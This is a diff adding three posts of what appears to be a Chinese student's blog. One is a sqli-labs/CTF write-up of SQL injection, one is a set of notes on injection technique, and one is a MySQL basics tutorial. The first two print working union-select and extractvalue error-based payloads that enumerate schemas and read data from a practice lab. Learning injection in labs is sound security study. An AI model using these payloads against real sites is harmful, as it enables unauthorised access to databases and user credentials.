@@ -71,6 +71,1168 @@
       <div class="outer">
         <section id="main">
   
+    <article id="post-SQL注入题解" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/" class="article-date">
+  <time class="dt-published" datetime="2026-12-08T09:04:58.000Z" itemprop="datePublished">2026-12-08</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/">SQL注入题解</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>less1.</p>
+<h2 id="步骤-1：判断注入类型"><a href="#步骤-1：判断注入类型" class="headerlink" title="步骤 1：判断注入类型"></a>步骤 1：判断注入类型</h2><ol>
+<li>输入 <code>?id=1&#39;</code>，页面报错，说明存在单引号字符型注入；</li>
+<li>试出回显位置：联合查询后，第 2、3 个位置可以回显内容（<code>Login name</code>、<code>Password</code>）。</li>
+</ol>
+<h2 id="步骤-2：查询所有数据库"><a href="#步骤-2：查询所有数据库" class="headerlink" title="步骤 2：查询所有数据库"></a>步骤 2：查询所有数据库</h2><p>payload：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1&#x27; union select 1,group_concat(schema_name),3 from information_schema.schemata --+</span><br></pre></td></tr></table></figure>
+
+<p>结果：<code>ctftraining,information_schema,mysql,performance_schema,security,test</code></p>
+<ul>
+<li><code>security</code>：sqli-labs 原库（存放 users）</li>
+<li><code>ctftraining</code>：题目新增库，flag 在这个库里</li>
+</ul>
+<h2 id="步骤-3：查询-ctftraining-库中的表"><a href="#步骤-3：查询-ctftraining-库中的表" class="headerlink" title="步骤 3：查询 ctftraining 库中的表"></a>步骤 3：查询 ctftraining 库中的表</h2><p>payload：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1&#x27; union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=&#x27;ctftraining&#x27; --+</span><br></pre></td></tr></table></figure>
+
+<p>结果：<code>flag,news,users</code>，存在 <code>flag</code> 表。</p>
+<h2 id="步骤-4：查询-flag-表字段"><a href="#步骤-4：查询-flag-表字段" class="headerlink" title="步骤 4：查询 flag 表字段"></a>步骤 4：查询 flag 表字段</h2><p>payload：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1&#x27; union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=&#x27;ctftraining&#x27; and table_name=&#x27;flag&#x27; --+</span><br></pre></td></tr></table></figure>
+
+<p>得到字段名为 <code>flag</code>。</p>
+<h2 id="步骤-5：读取-flag-值"><a href="#步骤-5：读取-flag-值" class="headerlink" title="步骤 5：读取 flag 值"></a>步骤 5：读取 flag 值</h2><p>payload：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1&#x27; union select 1,flag,3 from ctftraining.flag --+</span><br></pre></td></tr></table></figure>
+
+<p>页面回显拿到 flag，复制提交。</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/08/SQL%E6%B3%A8%E5%85%A5%E9%A2%98%E8%A7%A3/" data-id="cmxerdar00002j08f8mca3iyq" data-title="SQL注入题解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-SQL注入1" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/07/SQL%E6%B3%A8%E5%85%A51/" class="article-date">
+  <time class="dt-published" datetime="2026-12-07T09:32:05.000Z" itemprop="datePublished">2026-12-07</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/07/SQL%E6%B3%A8%E5%85%A51/">SQL注入1.</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>what is:通过一条精巧的语句绕过限制，查询到想要的信息！</p>
+<p>如何判断是数字型注入还是字符型注入：</p>
+<ol>
+<li>字符型注入：传入的参数是字符串，SQL 里一般用单引号 <code>&#39;</code> 包裹。<br>例：<code>select * from user where name=&#39;输入内容&#39;</code>，用 <code>&#39;</code> 可以闭合原有引号，篡改语句。</li>
+</ol>
+<p>​      数字型注入：传入的参数是整数，不需要引号包裹。<br>​       例：<code>select * from user where id=1</code>，直接拼接数字，不需要单引号。<img src="/2026/12/07/SQL注入1/image-20261207210805068.png" alt="image-20261207210805068" style="zoom:50%;" /></p>
+<p>如何判断闭合方式</p>
+<p>字符型注入，我们在2后输入的单引号挤掉了原来的引号，报错</p>
+<img src="/2026/12/07/SQL注入1/image-20261207210723448.png" alt="image-20261207210723448" style="zoom:50%;" />
+
+<p>判断方法：故意多输入一个引号，看报错信息<br>原理：<br>我们传 id&#x3D;1’，等于额外多加一个 ‘。如果刚好和后端的结构撞在一起，MySQL 就会报错，报错提示会告诉你它在哪 “语法崩了”。</p>
+<ol>
+<li>Less-1 例子<br>访问：?id&#x3D;1’<br>拼出来的 SQL：<br>sql<br>￼<br>￼<br>select * from users where id&#x3D;’1’’;<br>￼<br>本来后端自带一对 ‘，你又多加了一个 ‘，现在引号数量乱了。<br>报错写的：near ‘1’’<br>意思：出错的地方是 1’ 这里，说明原来包裹参数的符号就是 单引号 ‘。</li>
+<li>Less-3 例子<br>访问：?id&#x3D;1’<br>后端原本是：where id&#x3D;(‘1’)<br>拼接之后变成：where id&#x3D;(‘1’’)<br>报错提示 near ‘1’’)<br>报错里带了 ‘)，说明原来的闭合结构是：’)（单引号加右括号）</li>
+</ol>
+<p>在 MySQL 里，– 是 SQL 注释符号，意思是：从 – 开始，这一行后面所有代码数据库全都忽略、不执行。<br>那个 + 不是注释的一部分！是用来代替空格的（浏览器地址栏里，空格有时候会出问题，+ 代表空格）。<br>本质是 – （– 后面必须带空格，MySQL 才认成注释）。<br>￼<br>拿 Less3 举例，原后端 SQL：<br>sql<br>￼<br>￼<br>select * from users where id&#x3D;(‘1’);<br>￼<br>我们传入 payload：1’) and 1&#x3D;2 –+<br>拼出来：<br>sql<br>￼<br>￼<br>select * from users where id&#x3D;(‘1’) and 1&#x3D;2 –+’);<br>￼<br>拆开看：</p>
+<ol>
+<li>(‘1’)：我们输入的 ‘) 刚好把前面的单引号、括号闭合好了；</li>
+<li>and 1&#x3D;2：我们自己加的判断条件，正常执行；</li>
+<li>–+：告诉数据库：后面那一段 ‘); 不要执行！<br>如果不加 –+，拼出来是这样：<br>sql<br>￼<br>￼<br>select * from users where id&#x3D;(‘1’) and 1&#x3D;2 ‘);<br>￼<br>末尾多出来一个 ‘);，SQL 语法就乱了，直接报错，注入失败。<br>✅ –+ 的作用一句话：<br>把后端原本写死在语句末尾的引号、括号给 “屏蔽掉”，不让它造成语法错误，保证我们写的注入语句可以顺利跑起来。</li>
+</ol>
+<p>总结：丢一个引号进去，看数据库报错的内容，报错最后多出的符号，就是网站用来包裹参数的闭合符。 找到闭合符之后，后面写 and、or 这些注入语句，再用 <code>--+</code> 注释掉剩下的内容，注入语句才能正常跑。</p>
+<img src="/2026/12/07/SQL注入1/image-20261207212748018.png" alt="image-20261207212748018" style="zoom:25%;" />
+
+<p>联合注入（union）：</p>
+<p>先确定前面的列数：确认闭合：’<br>2. ?id&#x3D;1’ order by 1 – 正常<br>3. ?id&#x3D;1’ order by 2 – 正常<br>4. ?id&#x3D;1’ order by 3 – 正常<br>5. ?id&#x3D;1’ order by 4 – 报错<br>结论：该查询一共 3 列。</p>
+<p>再确定显现位</p>
+<p>union 是把两条 select 的结果合并。<br>前面 id&#x3D;1’ 是成立的，会返回一条合法记录；MySQL 默认 union 去重，网站代码一般只取第一条结果展示。于是页面优先展示前面正常查到的用户数据，后面我们写的 1,2,database() 那一行被藏住了。<br>解决办法<br>把前面条件改成不成立，让前半部分查不到内容，页面就会展示 union 后面我们构造的结果：<br>?id&#x3D;-1’ union select 1,2,database() –+<br>￼<br>• -1 在这个表里不存在，前面查询返回空<br>• 页面就输出 1,2,database()，你就能看到当前数据库名字<br>顺带看位置<br>select 1,2,database() 三个值分别对应三列：<br>• 第 1 列：1<br>• 第 2 列：2<br>• 第 3 列：database()<br>如果回显出来看到 2 出现在 Your Login name 的位置，说明第二列是用户名的回显位；第三列是密码回显位，之后就可以在对应位置放 version()、user()或者查表语句。</p>
+<img src="/2026/12/07/SQL注入1/image-20261207213818029.png" alt="image-20261207213818029" style="zoom:25%;" />
+
+
+
+
+
+<img src="/2026/12/07/SQL注入1/image-20261207221421789.png" alt="image-20261207221421789" style="zoom:25%;" />
+
+<ul>
+<li>第 2 列、第 3 列是页面会打印出来的回显点，第 1 列页面不展示</li>
+<li>以后想拿数据，就把查询函数放到<strong>第 2 列或者第 3 列</strong></li>
+</ul>
+<p>基本步骤：</p>
+<img src="/2026/12/07/SQL注入1/image-20261207220338995.png" alt="image-20261207220338995" style="zoom:25%;" />
+
+<img src="/2026/12/07/SQL注入1/image-20261207222626300.png" alt="image-20261207222626300" style="zoom:25%;" />
+
+<p>实例：&#96;</p>
+<ul>
+<li>information_schema.TABLES&#96;：整张表作用 —— 记录 MySQL 实例里<strong>所有库、所有表</strong>的清单。</li>
+<li>所以注入的时候查这张表，就是为了读出目标网站的表名。</li>
+</ul>
+<p>会读出 MySQL 里<strong>所有数据库的全部表名</strong>，数量非常多，混杂系统表，不方便找目标。</p>
+<p>但是一次只能现出一个</p>
+<p><code>from</code> 后面写的就是<strong>你要从哪一张表拿数据</strong></p>
+<img src="/2026/12/07/SQL注入1/image-20261208101101631.png" alt="image-20261208101101631" style="zoom:50%;" />
+
+
+
+<p>所以用group_concat（）函数取出所有</p>
+<ul>
+<li><code>where table_schema=&#39;security&#39;</code>：<code>table_schema</code> 就是数据库名字；这条语句加了过滤，<strong>只查 security 这个库里面的表</strong>，也就是 sqli-labs 的业务库。</li>
+<li><code>security</code> 是这个靶场存放账号密码的数据库。</li>
+</ul>
+<img src="/2026/12/07/SQL注入1/image-20261208101012798.png" alt="image-20261208101012798" style="zoom:25%;" />
+
+
+
+
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">where table_schema=database()</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>database()</code> 是 MySQL 函数，返回<strong>当前正在使用的数据库</strong>（这里就是 <code>security</code>）；</li>
+</ul>
+<img src="/2026/12/07/SQL注入1/image-20261208102711528.png" alt="image-20261208102711528" style="zoom:50%;" />
+
+<p>有很多无用的信息所以加where限定条件</p>
+<img src="/2026/12/07/SQL注入1/image-20261208102952750.png" alt="image-20261208102952750" style="zoom:50%;" />
+
+<img src="/2026/12/07/SQL注入1/image-20261208103205332.png" alt="image-20261208103205332" style="zoom:50%;" />
+
+<img src="/2026/12/07/SQL注入1/image-20261208103255247.png" alt="image-20261208103255247" style="zoom:50%;" />
+
+<img src="/2026/12/07/SQL注入1/image-20261208103344502.png" alt="image-20261208103344502" style="zoom:200%;" />
+
+
+
+
+
+<p>实战：</p>
+<img src="/2026/12/07/SQL注入1/image-20261208110339892.png" alt="image-20261208110339892" style="zoom:25%;" />
+
+<p>注意最外面单引号是<strong>报错里用来框住出错片段的单引号，是 MySQL 报错提示的排版符号，不是 SQL 里面用来闭合变量的引号。</strong></p>
+<img src="/2026/12/07/SQL注入1/image-20261208111735529.png" alt="image-20261208111735529" style="zoom:25%;" />
+
+<img src="/2026/12/07/SQL注入1/image-20261208112400522.png" alt="image-20261208112400522" style="zoom:25%;" />
+
+<img src="/2026/12/07/SQL注入1/image-20261208114757636.png" alt="image-20261208114757636" style="zoom:25%;" />
+
+<p><img src="/2026/12/07/SQL%E6%B3%A8%E5%85%A51/image-20261208163446422.png" alt="image-20261208163446422"></p>
+<img src="/2026/12/07/SQL注入1/image-20261208164443501.png" alt="image-20261208164443501" style="zoom:50%;" />
+
+
+
+<p>实例2.</p>
+<p>extractvalue 是 MySQL 里的一个工具，作用就是：在一段 XML 文本里面，按 “路径” 把想要的内容抠出来。<br>这张图里的情况：<br>• 数据库表名叫 xml，表里有一列叫 doc，这一列存的就是 XML 文本（一本本图书的信息）。<br>• 函数两个参数：</p>
+<ol>
+<li>第一个：doc → 从这个字段里拿 XML 原文</li>
+<li>第二个：像路径一样的文字（XPath），告诉它去哪找，和文件路径很像，&#x2F;book&#x2F;author&#x2F;surname 就是：根往下找到 book，再找到 author，再找到 surname（作者姓氏）。</li>
+</ol>
+<p>判断单引号闭合，共有三个列后，发现页面不能回显，用报错注入</p>
+<img src="/2026/12/07/SQL注入1/image-20261208211143606.png" alt="image-20261208211143606" style="zoom:25%;" />
+
+<img src="/2026/12/07/SQL注入1/image-20261208172456884.png" alt="image-20261208172456884" style="zoom:25%;" />
+
+<p>通过输入错误信息得到我们当前使用的是security这个库</p>
+<p> 0x7e<br>十六进制，对应字符 ~。<br>concat(0x7e, (select database())) 就是把 ~ 和数据库名拼在一起，例如 ~security。<br>加 ~ 的目的：让整个字符串变成一个非法 XPath，触发报错。</p>
+<ul>
+<li><code>extractvalue(1, ...)</code>：第一个参数随便填一个数字就行，这里不需要真实 XML，只是借用这个函数报错。</li>
+<li><code>select database()</code>：查询当前数据库名字，这里结果是 <code>security</code></li>
+</ul>
+<p>数据库把我们拼好的非法路径 <code>~security</code> 放进报错提示里，我们就看到数据库名是 <code>security</code>。</p>
+<img src="/2026/12/07/SQL注入1/image-20261208172906771.png" alt="image-20261208172906771" style="zoom:25%;" />
+
+<p>回显路径内容</p>
+<img src="/2026/12/07/SQL注入1/image-20261208173531630.png" alt="image-20261208173531630" style="zoom:25%;" />
+
+<p>显示出当前库名</p>
+<img src="/2026/12/07/SQL注入1/image-20261208173818272.png" alt="image-20261208173818272" style="zoom:50%;" />
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/07/SQL%E6%B3%A8%E5%85%A51/" data-id="cmxerdaqz0001j08f641hc5s4" data-title="SQL注入1." class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-mysql-1" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/mysql-1/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T12:14:31.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/mysql-1/">mysql.1</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>SQL语言：</p>
+<img src="/2026/12/05/mysql-1/image-20261206094035668.png" alt="image-20261206094035668" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206094141202.png" alt="image-20261206094141202" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206094209627.png" alt="image-20261206094209627" style="zoom:25%;" />
+
+<p>相关术语：</p>
+<img src="/2026/12/05/mysql-1/image-20261206152053360.png" alt="image-20261206152053360" style="zoom:25%;" />
+
+
+
+
+
+<p>创建数据库：</p>
+<p>语法：CREATE DATABASE 数据库名 DEFAULT CHARACTER SET 字符编码;</p>
+<ol>
+<li><strong><code>DEFAULT CHARACTER SET</code></strong> 翻译：<strong>默认字符集</strong>。 意思是：这个数据库里面新建表的时候，如果没有单独指定编码，就自动用这里设置的编码。</li>
+<li><strong><code>utf8</code>（字符编码）</strong> 字符编码就是一套规则：把文字、符号翻译成 MySQL 能保存的二进制。<code>utf8</code> 就是一种支持多国文字的编码，用来存中文。</li>
+<li>注意：MySQL 的 utf8 不是真正完整的 UTF‑8，它最多 3 字节，不能存 emoji（表情）和一些生僻字；<br>完整版本叫 utf8mb4</li>
+</ol>
+<p>实战：</p>
+<p>错误：不加；  <img src="/2026/12/05/mysql-1/image-20261206103010144.png" alt="image-20261206103010144" style="zoom:25%;" /></p>
+<p>删除数据库：</p>
+<img src="/2026/12/05/mysql-1/image-20261206103504994.png" alt="image-20261206103504994" style="zoom:25%;" />
+
+<p>选择数据库：<strong>选择数据库（切换数据库）</strong>，就是告诉 MySQL：我接下来写的表操作、查询，默认都在这个库里执行</p>
+<img src="/2026/12/05/mysql-1/image-20261206103809686.png" alt="image-20261206103809686" style="zoom:25%;" />
+
+<p>mysql数据类型：</p>
+<ul>
+<li><code>tinyint</code>：<strong>1 字节</strong> → 能用这 8 个 0&#x2F;1 组合，表达从 -128 到 127 的数</li>
+<li><code>smallint</code>：<strong>2 字节</strong> → 两倍的空间，能表示更大范围数字</li>
+<li><code>int</code>：4 字节，<code>bigint</code>：8 字节</li>
+</ul>
+<img src="/2026/12/05/mysql-1/image-20261206105859839.png" alt="image-20261206105859839" style="zoom:25%;" />
+
+<p>&#96;</p>
+<table>
+<thead>
+<tr>
+<th align="left">类型</th>
+<th align="left">字节</th>
+<th align="left">有符号范围</th>
+<th align="left">无符号范围</th>
+<th align="left">使用场景</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>TINYINT</code></td>
+<td align="left">1</td>
+<td align="left">-128～127</td>
+<td align="left">0～255</td>
+<td align="left">状态标记、性别、开关、少量分类（启用 &#x2F; 禁用、类型码），<strong>一般不做主 id</strong><a target="_blank" rel="noopener" href="https://dev.mysql.com/doc/refman/8.4/en/integer-types.html?f_link_type=f_linkinlinenote&flow_extra=eyJkb2NfcG9zaXRpb24iOjAsImRvY19pZCI6ImM1YjViMzQzZDUxMGU5OGYtODY0ZGRhZmM3YjdmODIzMCIsImlubGluZV9kaXNwbGF5X3Bvc2l0aW9uIjowfQ==">MySQL</a></td>
+</tr>
+<tr>
+<td align="left"><code>SMALLINT</code></td>
+<td align="left">2</td>
+<td align="left">-32768～32767</td>
+<td align="left">0～65535</td>
+<td align="left">数量不多的分类表、年份、小序号；很少做主自增 id</td>
+</tr>
+<tr>
+<td align="left"><code>MEDIUMINT</code></td>
+<td align="left">3</td>
+<td align="left">-8388608～8388607</td>
+<td align="left">0～16777215</td>
+<td align="left">中等规模编号，课堂练习偶尔会见到，现实用得少</td>
+</tr>
+<tr>
+<td align="left"><code>INT</code>（INTEGER）</td>
+<td align="left">4</td>
+<td align="left">-2147483648～2147483647</td>
+<td align="left">0～4294967295</td>
+<td align="left"><strong>学习、普通业务最常用主键 id</strong>；预估行数不会超过 42 亿时够用</td>
+</tr>
+<tr>
+<td align="left"><code>BIGINT</code></td>
+<td align="left">8</td>
+<td align="left">-9223372036854775808～9223372036854775807</td>
+<td align="left">0～18446744073709551615</td>
+<td align="left">数据量大、会持续增长的表；现在很多新项目主键直接选它，避免 id 溢出</td>
+</tr>
+</tbody></table>
+<p>int(3) zerofill<code>存数字</code>2<code>，查询出来展示成 </code>002<code>。 但是！照样可以存 </code>1234<code>，它不会因为写了 </code>(3)&#96; 就只能存 3 位</p>
+<ol>
+<li><code>CHAR(n)</code> 固定长度</li>
+</ol>
+<p>定义：最多存 <code>n</code> 个字符。<strong>不管你实际写几个字，它都占 n 对应的固定空间。</strong></p>
+<p>例子：<code>char(6)</code></p>
+<ul>
+<li>存 <code>hi</code>（2 个字符）：数据库依然分配好 6 个字符位置，后面补齐空格。</li>
+<li>好处：读取速度快；缺点：浪费空间。</li>
+<li>适合：长度基本固定的数据，比如身份证号、性别、手机号。</li>
+</ul>
+<ol start="2">
+<li>可变长度（varchar、各种 text）</li>
+</ol>
+<p><strong>占多少空间 ≈ 你实际写了多少字符，不会预先占满全部上限。</strong></p>
+<p>例子：<code>varchar(20)</code></p>
+<ul>
+<li>存 <code>hi</code>：只占用少量空间 + 一点点长度标记，不会直接占用 20 字符的位置。</li>
+<li>上限只是规定：最多不能超过这个数，不是一定要占满。</li>
+<li>适合：长短不确定的内容，姓名、简介、文章</li>
+</ul>
+<img src="/2026/12/05/mysql-1/image-20261206110054791.png" alt="image-20261206110054791" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206110202918.png" alt="image-20261206110202918" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206110249702.png" alt="image-20261206110249702" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206110321878.png" alt="image-20261206110321878" style="zoom:25%;" />
+
+<p><code>BLOB</code> 是原始二进制，它不是文字，不需要字符集，数据库不会去翻译它。</p>
+<p>创建表：</p>
+<img src="/2026/12/05/mysql-1/image-20261206111514233.png" alt="image-20261206111514233" style="zoom:25%;" />
+
+<p>删除表：drop table 表名</p>
+<p>修改表：</p>
+<ol>
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206112131688.png" alt="image-20261206112131688" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206112242610.png" alt="image-20261206112242610" style="zoom:25%;" />
+
+<ol start="2">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206112719439.png" alt="image-20261206112719439" style="zoom:25%;" />
+
+<ol start="3">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206153619572.png" alt="image-20261206153619572" style="zoom:25%;" />
+
+<ol start="4">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206153822353.png" alt="image-20261206153822353" style="zoom:25%;" />
+
+<ol start="5">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206153939933.png" alt="image-20261206153939933" style="zoom:25%;" />
+
+<ol start="6">
+<li></li>
+</ol>
+<p>mysql中的约束：</p>
+<img src="/2026/12/05/mysql-1/image-20261206154851601.png" alt="image-20261206154851601" style="zoom:25%;" />
+
+<ol>
+<li><strong>主键约束 PRIMARY KEY</strong> 规矩：这个格子<strong>不能空、不能重复</strong>。 好比学号，每个人只有唯一学号，不能为空，用来单独确定这一条学生信息。</li>
+<li><strong>外键约束 FOREIGN KEY</strong> 规矩：这一列的值，必须在另一张表的主键里面存在，可以为空、可以重复。 比如 “班级编号”，学生表里的班级号，一定要在班级表里面有对应的班级；保证两张表数据对上，也就是参照完整性。</li>
+<li><strong>唯一性约束 UNIQUE</strong> 规矩：这一列不能出现重复值，但是<strong>可以是空</strong>。 比如身份证号，要求不重复；和主键区别：主键同时要求非空，unique 允许空，一张表也可以有多个 unique。</li>
+<li><strong>非空约束 NOT NULL</strong> 规矩：这一列<strong>不许留空</strong>，但是内容可以重复。 比如学生姓名，要求必须填上名字，大家名字可以重名，但是不能空着不写。</li>
+<li><strong>检查约束 CHECK</strong> 规矩：自己写条件，数据必须符合条件。 比如年龄 <code>age &gt; 0</code>，不能填负数。 补充：新版本 MySQL 已经支持 check，老版本不生效</li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206155131484.png" alt="image-20261206155131484" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206155202503.png" alt="image-20261206155202503" style="zoom:25%;" />
+
+<p>单一主键：只靠 1 列就能唯一确定一行<br>• 联合主键：单独一列可以重复，要好几列合在一起，整体不能重复<br>① 单一主键<br>例子：学生表，用学号当主键。<br>学号这一列，不能空、不能重复。<br>只要两条记录学号一样 → 违规。<br>就像身份证号，一个号只能对应一个人。</p>
+<p>② 联合主键（复合主键）</p>
+<p>例子：选课表（学生选课程） 用 <code>学号 + 课程号</code> 一起作为主键。 规则：</p>
+<ul>
+<li>同一个学生，可以选多门课 → 学号单独可以重复</li>
+<li>同一门课，可以被很多学生选 → 课程号单独也可以重复</li>
+<li>但是：<strong>同一个学生不能重复选同一门课</strong>。也就是学号、课程号全都一样，才违规。</li>
+</ul>
+<img src="/2026/12/05/mysql-1/image-20261206160526613.png" alt="image-20261206160526613" style="zoom:50%;" />
+
+<p>要添加联合主键约束是在列名后加逗号列名</p>
+<img src="/2026/12/05/mysql-1/image-20261206161709204.png" alt="image-20261206161709204" style="zoom:50%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206165621163.png" alt="image-20261206165621163" style="zoom:25%;" />
+
+
+
+<ol>
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206171808507.png" alt="image-20261206171808507" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261206172732743.png" alt="image-20261206172732743" style="zoom:25%;" />
+
+<ol start="2">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206173040294.png" alt="image-20261206173040294" style="zoom:25%;" />
+
+<ol start="3">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261206173213368.png" alt="image-20261206173213368" style="zoom:25%;" />
+
+<ol start="4">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207095100166.png" alt="image-20261207095100166" style="zoom:25%;" />
+
+<table>
+<thead>
+<tr>
+<th>约束类型</th>
+<th>命名示例</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>主键</td>
+<td>一般直接叫 PRIMARY，很少自定义</td>
+<td>主键</td>
+</tr>
+<tr>
+<td>唯一约束</td>
+<td><code>uk_字段名</code></td>
+<td>uk &#x3D; unique key</td>
+</tr>
+<tr>
+<td>外键</td>
+<td><code>fk_表名_关联表</code></td>
+<td>fk &#x3D; foreign key</td>
+</tr>
+<tr>
+<td>检查约束</td>
+<td><code>ck_字段名</code></td>
+<td>ck &#x3D; check</td>
+</tr>
+</tbody></table>
+<p>. 区分两个容易混的东西</p>
+<ul>
+<li><strong>字段名</strong>：<code>id</code>、<code>name</code>，列的名字</li>
+<li><strong>约束名</strong>：给 “规则” 起的名字，这个规则作用在字段上</li>
+</ul>
+<ol start="5">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207095708274.png" alt="image-20261207095708274" style="zoom:25%;" />
+
+<ol start="6">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207095734690.png" alt="image-20261207095734690" style="zoom:25%;" />
+
+<ol start="7">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207100017576.png" alt="image-20261207100017576" style="zoom:25%;" />
+
+
+
+
+
+
+
+<ol>
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207101250031.png" alt="image-20261207101250031" style="zoom:25%;" />
+
+
+
+<img src="/2026/12/05/mysql-1/image-20261207101420234.png" alt="image-20261207101420234" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207101453913.png" alt="image-20261207101453913" style="zoom:25%;" />
+
+
+
+<p>疑惑：常量插入中如果只插入一个列的新值，在同一行的其他列中是空吗</p>
+<p>答：如果字段是 自增主键：自动生成编号，不为空<br>2. 如果字段设置了 DEFAULT 默认值：填入默认值<br>3. 如果字段允许 NULL、没有默认值：结果是 NULL<br>4. 如果字段写了 NOT NULL、没有默认值、不是自增：直接报错，插入失败</p>
+<ol start="2">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207102119331.png" alt="image-20261207102119331" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207102245107.png" alt="image-20261207102245107" style="zoom:25%;" />
+
+<ol start="3">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207110015262.png" alt="image-20261207110015262" style="zoom:25%;" />
+
+
+
+<img src="/2026/12/05/mysql-1/image-20261207105944537.png" alt="image-20261207105944537" style="zoom:25%;" />
+
+<p>UPDATE 表名：指定要修改哪一张表<br>• SET：后面写要改成什么值，可以同时改多个字段，逗号隔开</p>
+<p><code>WHERE 条件</code>：筛选出<strong>哪一行 &#x2F; 哪些行</strong>要修改</p>
+<p>例子解析：表：emp3<br>• 修改内容：address 字段的值改为 BeiJing<br>• 范围：只修改 emp_id &#x3D; 1 的那一行</p>
+<p>注意：</p>
+<ul>
+<li><p><code>WHERE</code> 条件一般用主键、唯一字段，精准锁定一行；</p>
+</li>
+<li><p>可以同时修改多列：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">update emp3 set address=&#x27;Beijing&#x27;, name=&#x27;张三&#x27; where emp_id=1;</span><br></pre></td></tr></table></figure></li>
+</ul>
+<ol start="4">
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207110542119.png" alt="image-20261207110542119" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207110813052.png" alt="image-20261207110813052" style="zoom:25%;" />
+
+<p>注意：清空表后，只是表中的内容没了，但是表还存在</p>
+<img src="/2026/12/05/mysql-1/image-20261207162310708.png" alt="image-20261207162310708" style="zoom:25%;" />
+
+
+
+
+
+
+
+<ol>
+<li></li>
+</ol>
+<img src="/2026/12/05/mysql-1/image-20261207162654832.png" alt="image-20261207162654832" style="zoom:50%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207163004702.png" alt="image-20261207163004702" style="zoom:50%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207163758720.png" alt="image-20261207163758720" style="zoom:25%;" />
+
